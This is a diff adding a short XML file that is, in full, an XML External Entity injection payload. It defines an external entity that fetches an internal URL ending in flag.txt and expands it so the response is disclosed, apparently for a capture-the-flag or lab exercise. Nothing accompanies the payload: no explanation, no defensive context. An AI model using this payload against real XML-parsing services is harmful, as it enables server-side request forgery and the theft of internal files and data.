@@ -1,0 +1,3 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE a [<!ENTITY p SYSTEM "http://resource:3000/api/_resource/flag.txt">]>
+<a>&p;</a>
